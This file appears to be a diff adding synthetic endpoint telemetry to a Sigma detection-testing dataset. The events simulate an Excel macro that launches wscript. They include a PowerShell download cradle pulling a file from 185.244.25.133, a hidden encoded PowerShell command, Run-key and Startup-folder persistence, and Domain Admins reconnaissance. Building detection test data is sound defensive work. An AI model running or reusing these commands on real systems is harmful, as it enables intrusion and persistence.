@@ -1,0 +1,134 @@
+# Ataque atk-010: macro de Excel que lanza wscript (spec B6 §5)
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-oficina se miden
+# los FP: la regla vaga "Office lanza algo peligroso" arrastra los
+# scripts diarios de IT.
+
+- id: ax-010-e01
+  ts: '2026-04-18T11:22:05Z'
+  type: process_creation
+  host: FIN-PC-14
+  user: ACME\m.torres
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+    pid: 3520
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4788
+    cmdline: wscript.exe "C:\Users\m.torres\AppData\Local\Temp\macro_check.vbs"
+  integrity: Medium
+- id: ax-010-e02
+  ts: '2026-04-18T11:22:02Z'
+  type: file_create
+  host: FIN-PC-14
+  user: ACME\m.torres
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+    pid: 3520
+  file:
+    path: C:\Users\m.torres\AppData\Local\Temp\macro_check.vbs
+    name: macro_check.vbs
+- id: ax-010-e03
+  ts: '2026-04-18T11:22:14Z'
+  type: process_creation
+  host: FIN-PC-14
+  user: ACME\m.torres
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4788
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4833
+    cmdline: powershell.exe -nop -c (New-Object Net.WebClient).DownloadString('http://185.244.25.133/up.jar')
+  integrity: Medium
+- id: ax-010-e04
+  ts: '2026-04-18T11:22:19Z'
+  type: network_connection
+  host: FIN-PC-14
+  user: ACME\m.torres
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4833
+  dst:
+    ip: 185.244.25.133
+    port: 80
+    hostname: cdn-jarupdates.com
+  protocol: tcp
+  direction: outbound
+- id: ax-010-e05
+  ts: '2026-04-18T11:22:31Z'
+  type: file_create
+  host: FIN-PC-14
+  user: ACME\m.torres
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4833
+  file:
+    path: C:\Users\m.torres\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\excelhost.vbs
+    name: excelhost.vbs
+- id: ax-010-e06
+  ts: '2026-04-18T11:23:02Z'
+  type: registry_set
+  host: FIN-PC-14
+  user: ACME\m.torres
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4788
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: ExcelHost
+    data: wscript.exe C:\Users\m.torres\AppData\Roaming\excelhost.dll
+- id: ax-010-e07
+  ts: '2026-04-18T11:24:47Z'
+  type: process_creation
+  host: FIN-PC-14
+  user: ACME\m.torres
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4788
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 4901
+    cmdline: cmd.exe /c ipconfig /all
+  integrity: Medium
+- id: ax-010-e08
+  ts: '2026-04-18T11:25:33Z'
+  type: network_connection
+  host: FIN-PC-14
+  user: ACME\m.torres
+  process:
+    image: C:\Users\m.torres\AppData\Roaming\excelhost.dll
+    pid: 4944
+  dst:
+    ip: 185.244.25.133
+    port: 443
+    hostname: cdn-jarupdates.com
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 1280
+- id: ax-010-e09
+  ts: '2026-04-18T11:26:10Z'
+  type: process_creation
+  host: FIN-PC-14
+  user: ACME\m.torres
+  parent:
+    image: C:\Users\m.torres\AppData\Roaming\excelhost.dll
+    pid: 4944
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4988
+    cmdline: powershell.exe -nop -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-010-e10
+  ts: '2026-04-18T11:27:05Z'
+  type: process_creation
+  host: FIN-PC-14
+  user: ACME\m.torres
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4988
+  process:
+    image: C:\Windows\System32\net.exe
+    pid: 5033
+    cmdline: net.exe group "Domain Admins" /domain
+  integrity: Medium
